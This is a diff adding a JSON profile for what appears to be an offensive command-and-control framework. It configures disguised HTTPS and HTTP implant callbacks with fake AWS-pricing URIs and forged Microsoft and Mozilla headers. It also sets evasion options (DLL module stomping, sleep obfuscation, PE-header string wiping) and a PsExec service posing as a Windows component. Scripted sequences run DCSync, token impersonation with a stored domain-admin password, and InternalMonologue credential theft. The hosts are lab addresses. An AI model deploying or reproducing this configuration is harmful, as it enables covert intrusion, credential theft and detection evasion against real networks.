@@ -1,0 +1,296 @@
+{
+    "admin_list": {
+        "admin": "password"
+    },
+    "click_script": {
+        "wmiexec": [
+            "wmiexec notepad",
+            "wmiexec explorer",
+            "wmiexec cmd"
+        ],
+        "wmiquery": [
+            "wmiquery select * from win32_operatingsystem",
+            "wmiquery select * from win32_process",
+            "wmiquery select * from win32_service",
+            "wmiquery select * from win32_networkadapter"
+        ],
+        "wmiquery-creds": [
+            "set_wmiconfig root\\SecurityCenter2",
+            "wmiquery select * from AntiVirusProduct",
+            "reset_wmiconfig"
+        ],
+        "psreflect": [
+            "set_child werfault.exe",
+            "psreflect echo $psversiontable",
+            "psreflect Get-WMIObject -query \"select * from win32_operatingsystem\""
+        ],
+        "run": [
+            "run cmd /c wmic bios get Manufacturer,Name,Version",
+            "run ipconfig"
+        ],
+        "schtasks": [
+            "schtquery",
+            "make_token network darkvortex.corp administrator admin@123",
+            "schtquery vortexdc full",
+            "revtoken"
+        ],
+        "dcsync-token": [
+            "make_token network darkvortex.corp administrator admin@123",
+            "dcsync",
+            "dcsync vendetta",
+            "revtoken"
+        ],
+        "ldap-sentinel": [
+            "objectClass=user",
+            "sentinel domain (&(objectClass=user)(objectCategory=person)(servicePrincipalName=*))"
+        ],
+        "sharp-reflection": [
+            "monologue",
+            "seatbelt"
+        ]
+    },
+    "autoruns": [
+        "sleep 0"
+    ],
+    "c2_handler": "0.0.0.0:8443",
+    "comm_enc_key": "WeiJeeWeiCufae2y",
+    "credentials": [
+        {
+            "creddomain": "darkvortex.corp",
+            "crednote": "Domain Admin Password",
+            "credpass": "admin@123",
+            "creduser": "administrator"
+        }
+    ],
+    "listeners": {
+        "primary-c2": {
+            "append": "\"}",
+            "append_response": "\"}",
+            "auth_count": 1,
+            "auth_type": false,
+            "c2_authkeys": [
+                "abcd@123"
+            ],
+            "c2_uri": [
+                "en/ec2/pricing",
+                "locale=en"
+            ],
+            "die_offline": false,
+            "empty_response": "{\"Info\":\"Ok\"}",
+            "request_headers": {
+                "content-type": "application/json",
+                "referrer": "microsoft.com"
+            },
+            "response_headers": {
+                "Server": "Apache/2.2.14 (Win32)",
+                "X-Backend-Server": "developer2.webapp.scl3.mozilla.com",
+                "X-Cache-Info": "not cacheable; meta data too large"
+            },
+            "host": "172.16.219.1",
+            "is_random": true,
+            "os_type": "windows",
+            "port": "443",
+            "prepend": "{\"channel\":\"",
+            "prepend_response": "{\"Output\":\"",
+            "rotational_host": "172.16.219.1",
+            "ssl": true,
+            "useragent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.93 Safari/537.36",
+            "stomp": "chakra.dll",
+            "sleep": 1,
+            "jitter": 0,
+            "delay_exec": 200,
+            "obfsleep": "APC",
+            "data_encoding": "Base64",
+            "fallback": "fallback-c2",
+            "fallback_counter": 10,
+            "key_strategy_type": "hostname",
+            "key_strategy_value": "DESKTOP-G15FRLS",
+            "killdate": "30 Jan 24 12:45 IST"
+        },
+        "fallback-c2": {
+            "append": "\"}",
+            "append_response": "\"}",
+            "auth_count": 1,
+            "auth_type": false,
+            "c2_authkeys": [
+                "password"
+            ],
+            "c2_uri": [
+                "test.asp"
+            ],
+            "die_offline": false,
+            "empty_response": "{\"HTTP\":\"OK\"}",
+            "request_headers": {
+                "content-type": "application/octet",
+                "referrer": "google.com"
+            },
+            "response_headers": {
+                "X-Backend-Server": "developer1.sec3912.scl3.mozilla.com",
+                "X-Cache-Info": "not cacheable; meta data too large"
+            },
+            "host": "172.16.219.1",
+            "is_random": true,
+            "os_type": "windows",
+            "port": "80",
+            "prepend": "{\"cookie\":\"",
+            "prepend_response": "{\"blob\":\"",
+            "rotational_host": "172.16.219.1",
+            "ssl": true,
+            "useragent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.93 Safari/537.36",
+            "sleep": 1,
+            "jitter": 0,
+            "obfsleep": "Pooling-0",
+            "data_encoding": "Base64",
+            "key_strategy_type": "hostname",
+            "key_strategy_value": "DESKTOP-G15FRLS",
+            "killdate": "30 Jan 24 12:45 IST"
+        }
+    },
+    "payload_config": {
+        "fallback-c2": {
+            "append": "\"}",
+            "append_response": "\"}",
+            "auth_count": 1,
+            "auth_type": false,
+            "c2_authkeys": [
+                "password"
+            ],
+            "c2_uri": [
+                "test.asp"
+            ],
+            "die_offline": false,
+            "empty_response": "{\"HTTP\":\"OK\"}",
+            "request_headers": {
+                "content-type": "application/octet",
+                "referrer": "google.com"
+            },
+            "response_headers": {
+                "X-Backend-Server": "developer1.sec3912.scl3.mozilla.com",
+                "X-Cache-Info": "not cacheable; meta data too large"
+            },
+            "host": "172.16.219.1",
+            "is_random": true,
+            "os_type": "windows",
+            "port": "80",
+            "prepend": "{\"cookie\":\"",
+            "prepend_response": "{\"blob\":\"",
+            "rotational_host": "172.16.219.1",
+            "ssl": true,
+            "useragent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.93 Safari/537.36",
+            "sleep": 1,
+            "jitter": 0,
+            "obfsleep": "Pooling-0",
+            "data_encoding": "Base64",
+            "key_strategy_type": "hostname",
+            "key_strategy_value": "DESKTOP-G15FRLS",
+            "killdate": "30 Jan 24 12:45 IST"
+        },
+        "smb": {
+            "c2_auth": "abcd@123",
+            "smb_pipe": "\\\\.\\pipe\\mynamedpipe",
+            "type": "SMB",
+            "stomp": "chakra.dll",
+            "obfsleep": "APC",
+            "key_strategy_type": "hostname",
+            "key_strategy_value": "DESKTOP-G15FRLS",
+            "killdate": "30 Jan 24 12:45 IST"
+        },
+        "tcp": {
+            "c2_auth": "abcd@123",
+            "host": "127.0.0.1",
+            "port": "10000",
+            "type": "TCP",
+            "stomp": "chakra.dll",
+            "obfsleep": "Pooling-1",
+            "key_strategy_type": "hostname",
+            "key_strategy_value": "DESKTOP-G15FRLS",
+            "killdate": "30 Jan 24 12:45 IST"
+        }
+    },
+    "psexec_config": {
+        "psexec_svc_desc": "Manages universal application core process that in Windows 8 and continues in Windows 10. It is used to determine whether universal apps installed from the Windows Store are declaring all of their permissions, like being able to access your telemetry, location or microphone. It helps to transact records of your universal apps with the trust and privacy settings of user.",
+        "psexec_svc_name": "TransactionBrokerService"
+    },
+    "ssl_cert": "cert.pem",
+    "ssl_key": "key.pem",
+    "webhook_listener": {
+        "primary-c2": {
+    	    "badger_init": false,
+    	    "badger_log": false,
+            "webhook_host": "https://localhost:9443"
+        }
+    },
+    "register_obj": {
+        "boftest64": {
+            "arch": "x64",
+            "file_path": "server_confs/bofs/obj/decltest64.o",
+            "description": "Sample BOF file to show x64 capabilities",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "decltest64",
+            "minimumArgCount": 1
+        },
+        "boftest86": {
+            "arch": "x86",
+            "file_path": "server_confs/bofs/obj/decltest86.o",
+            "description": "Sample BOF file to show x86 capabilities",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "decltest86",
+            "minimumArgCount": 1
+        }
+    },
+    "register_pe": {
+        "seatbelt": {
+            "file_path": "server_confs/sample_profile_pe/Seatbelt.exe",
+            "description": "Runs Seatbelt C# executable",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "seatbelt",
+            "minimumArgCount": 1
+        }
+    },
+    "register_pe_inline": {
+        "monologue": {
+            "file_path": "server_confs/sample_profile_pe/InternalMonologue.exe",
+            "description": "Runs InternalMonologue C# executable",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "monologue",
+            "minimumArgCount": 1
+        }
+    },
+    "register_exe": {
+        "handles": {
+            "arch" : "x64",
+            "file_path": "server_confs/sample_profile_pe/handle64.exe",
+            "description": "Lists all handles from all processes. Uses sysinternal's handle64.exe executable to run in memory",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "handles",
+            "minimumArgCount": 1
+        }
+    },
+    "register_dll": {
+        "boxreflect": {
+            "arch": "x64",
+            "file_path": "server_confs/sample_profile_pe/boxreflect.dll",
+            "description": "Loads a test reflective dll message box",
+            "artifact": "WINAPI",
+            "mainArgs": "NA",
+            "optionalArg": "NA",
+            "example": "boxcheck",
+            "minimumArgCount": 1,
+            "replace_str": {
+                "boxit": "\\x00\\x00\\x00\\x00\\x00",
+                "!This program cannot ": "\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00",
+                "be run in DOS mode.": "\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00"
+            }
+        }
+    }
+}
